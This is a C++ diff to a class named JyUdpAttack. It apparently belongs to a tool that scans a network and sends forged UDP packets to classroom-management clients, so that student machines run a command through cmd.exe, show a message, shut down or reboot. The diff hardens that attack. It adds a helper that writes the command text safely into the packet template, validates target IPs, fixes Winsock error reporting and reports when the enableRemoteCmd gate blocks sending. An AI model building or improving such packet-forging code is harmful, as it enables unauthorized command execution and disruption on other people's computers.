@@ -33,6 +33,19 @@ struct SendTask {
     BYTE data[SEND_BUFFER_SIZE];
 };
 
+// 把 UTF-16LE 文本写入指令包的指定偏移：先清空整个文本区，再按缓冲区剩余空间截断写入，终止符随清空得到保证。
+// 原实现按文本原长直接覆盖模板，有两个问题：
+//   1) 模板在文本区之后留有抓包时的残留字节（cmd 模板偏移 105 起是 "cmd.exe"），短文本之后没有终止符，
+//      接收端会把残留一并读出；
+//   2) 文本超出缓冲区剩余空间时 memcpy_s 触发无效参数。
+static void PutPacketText(BYTE* packet, size_t offset, const std::wstring& text) {
+    const size_t room = SEND_BUFFER_SIZE - offset;
+    const size_t maxChars = room / sizeof(wchar_t) - 1;
+    const size_t cnt = text.length() < maxChars ? text.length() : maxChars;
+    memset(packet + offset, 0, room);
+    memcpy_s(packet + offset, room, text.data(), cnt * sizeof(wchar_t));
+}
+
 void JyUdpAttack::ScanNetworkIP(HWND hWnd, std::wstring &start, std::wstring &end, std::wstring& host, std::wstring& current)
 {
     saningIPsAddrStart = start;
@@ -53,62 +66,71 @@ void JyUdpAttack::CheckStudentMainTCPPort(HWND hWnd)
 }
 void JyUdpAttack::SendCommand(std::wstring& ip, DWORD port, std::wstring& cmd)
 {
-    if (!enableRemoteCmd) {
-        OutputDebugString(L"UDP SendCommand 已被禁用（enableRemoteCmd=false）\n");
-        return;
-    }
     SendTask* task = new SendTask();
     task->cmdString = FormatString(L"[%s:%d] CMD => %s", ip.c_str(), port, cmd.c_str());
     task->ip = ip;
     task->port = port;
     task->inst = this;
+    if (!enableRemoteCmd) {
+        // 界面可见反馈：否则点击按钮后没有任何提示，无法区分“已禁用”与“故障”
+        OutputDebugString(L"UDP SendCommand 已被禁用（enableRemoteCmd=false）\n");
+        TaskFeedbackMessage(task, new std::wstring(L"未发送：UDP 远程指令已被禁用（enableRemoteCmd=false）"));
+        delete task;
+        return;
+    }
     memcpy_s(task->data, SEND_BUFFER_SIZE, basePack[BASE_PACK_CMD], PACK_BUFFER_SIZE);
-    memcpy_s(task->data + 100, SEND_BUFFER_SIZE - 100, cmd.data(), cmd.length() * sizeof(wchar_t));
+    PutPacketText(task->data, 100, cmd);
 
     CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)SendThread, task, NULL, NULL);
 }
 void JyUdpAttack::SendText(std::wstring& ip, DWORD port, std::wstring& cmd)
 {
-    if (!enableRemoteCmd) {
-        OutputDebugString(L"UDP SendText 已被禁用（enableRemoteCmd=false）\n");
-        return;
-    }
     SendTask* task = new SendTask();
     task->cmdString = FormatString(L"[%s:%d] MSG => %s", ip.c_str(), port, cmd.c_str());
     task->ip = ip;
     task->port = port;
     task->inst = this;
+    if (!enableRemoteCmd) {
+        OutputDebugString(L"UDP SendText 已被禁用（enableRemoteCmd=false）\n");
+        TaskFeedbackMessage(task, new std::wstring(L"未发送：UDP 远程指令已被禁用（enableRemoteCmd=false）"));
+        delete task;
+        return;
+    }
     memcpy_s(task->data, SEND_BUFFER_SIZE, basePack[BASE_PACK_MSG], PACK_BUFFER_SIZE);
-    memcpy_s(task->data + 56, SEND_BUFFER_SIZE - 56, cmd.data(), cmd.length() * sizeof(wchar_t));
+    PutPacketText(task->data, 56, cmd);
 
     CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)SendThread, task, NULL, NULL);
 }
 void JyUdpAttack::SendShutdown(std::wstring& ip, DWORD port)
 {
-    if (!enableRemoteCmd) {
-        OutputDebugString(L"UDP SendShutdown 已被禁用（enableRemoteCmd=false）\n");
-        return;
-    }
     SendTask* task = new SendTask();
     task->cmdString = FormatString(L"[%s:%d] => shutdown", ip.c_str(), port);
     task->ip = ip;
     task->port = port;
     task->inst = this;
+    if (!enableRemoteCmd) {
+        OutputDebugString(L"UDP SendShutdown 已被禁用（enableRemoteCmd=false）\n");
+        TaskFeedbackMessage(task, new std::wstring(L"未发送：UDP 远程指令已被禁用（enableRemoteCmd=false）"));
+        delete task;
+        return;
+    }
     memcpy_s(task->data, SEND_BUFFER_SIZE, basePack[BASE_PACK_SHUTDOWN], PACK_BUFFER_SIZE);
 
     CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)SendThread, task, NULL, NULL);
 }
 void JyUdpAttack::SendReboot(std::wstring& ip, DWORD port)
 {
-    if (!enableRemoteCmd) {
-        OutputDebugString(L"UDP SendReboot 已被禁用（enableRemoteCmd=false）\n");
-        return;
-    }
     SendTask* task = new SendTask();
     task->cmdString = FormatString(L"[%s:%d] => reboot", ip.c_str(), port);
     task->ip = ip;
     task->port = port;
     task->inst = this;
+    if (!enableRemoteCmd) {
+        OutputDebugString(L"UDP SendReboot 已被禁用（enableRemoteCmd=false）\n");
+        TaskFeedbackMessage(task, new std::wstring(L"未发送：UDP 远程指令已被禁用（enableRemoteCmd=false）"));
+        delete task;
+        return;
+    }
     memcpy_s(task->data, SEND_BUFFER_SIZE, basePack[BASE_PACK_REBOOT], PACK_BUFFER_SIZE);
 
     CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)SendThread, task, NULL, NULL);
@@ -116,7 +138,15 @@ void JyUdpAttack::SendReboot(std::wstring& ip, DWORD port)
 
 void JyUdpAttack::TaskFeedbackMessage(struct SendTask* task, std::wstring* msg) {
     *msg = task->cmdString + L" == " + *msg;
-    SendMessage(task->inst->sendResultReceivehWnd, WM_MY_SEND_ADD_RESULT, (WPARAM)msg, NULL);
+    // 所有权约定：指针经 WPARAM 移交给 AttackWindow::onWndProc，由它 delete。
+    // 若结果窗口已销毁，SendMessage 不会投递这条消息，继续移交就会泄漏，因此就地释放并转到调试输出。
+    HWND hWnd = task->inst->sendResultReceivehWnd;
+    if (hWnd && IsWindow(hWnd)) {
+        SendMessage(hWnd, WM_MY_SEND_ADD_RESULT, (WPARAM)msg, NULL);
+        return;
+    }
+    OutputDebugString(msg->c_str());
+    delete msg;
 }
 DWORD __stdcall JyUdpAttack::SendThread(void* data) {
     auto task = (SendTask*)data;
@@ -126,8 +156,13 @@ DWORD __stdcall JyUdpAttack::SendThread(void* data) {
     int sockfd;
     struct sockaddr_in dest_addr;
  
-    struct in_addr s;
-    InetPton(AF_INET, task->ip.c_str(), &s);
+    struct in_addr s = {};
+    // 解析失败时不得继续：原实现未检查返回值，会把数据包发往未初始化的地址
+    if (InetPton(AF_INET, task->ip.c_str(), &s) != 1) {
+        TaskFeedbackMessage(task, FormatStringPtr(L"目标 IP 地址无效：%s", task->ip.c_str()));
+        delete task;
+        return 1;
+    }
 
     dest_addr.sin_addr.s_addr = s.s_addr;
     dest_addr.sin_family = AF_INET;
@@ -135,23 +170,24 @@ DWORD __stdcall JyUdpAttack::SendThread(void* data) {
 
     //发UDP包
     sockfd = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
-    if (sockfd > 0) {
+    if (sockfd != INVALID_SOCKET) {
 
         int optval = 1;
         setsockopt(sockfd, SOL_SOCKET, SO_REUSEADDR, (const char*)&optval, sizeof(int));
 
         int sendBytes;
+        // Winsock 的错误码取自 WSAGetLastError，errno 在 Windows 上不会被套接字函数设置
         if ((sendBytes = sendto(sockfd,
             (const char*)task->data, sizeof(task->data), 0,
             (sockaddr*)&dest_addr, sizeof(sockaddr))) == -1)
-            TaskFeedbackMessage(task, FormatStringPtr(L"send失败: %d", errno));
+            TaskFeedbackMessage(task, FormatStringPtr(L"send失败: %d", WSAGetLastError()));
         else 
             TaskFeedbackMessage(task, FormatStringPtr(L"发送成功。%d 字节", sendBytes));
            
         closesocket(sockfd);
     }
     else 
-        TaskFeedbackMessage(task, FormatStringPtr(L"socket失败: %d", errno));
+        TaskFeedbackMessage(task, FormatStringPtr(L"socket失败: %d", WSAGetLastError()));
 
     delete task;
     return 0;
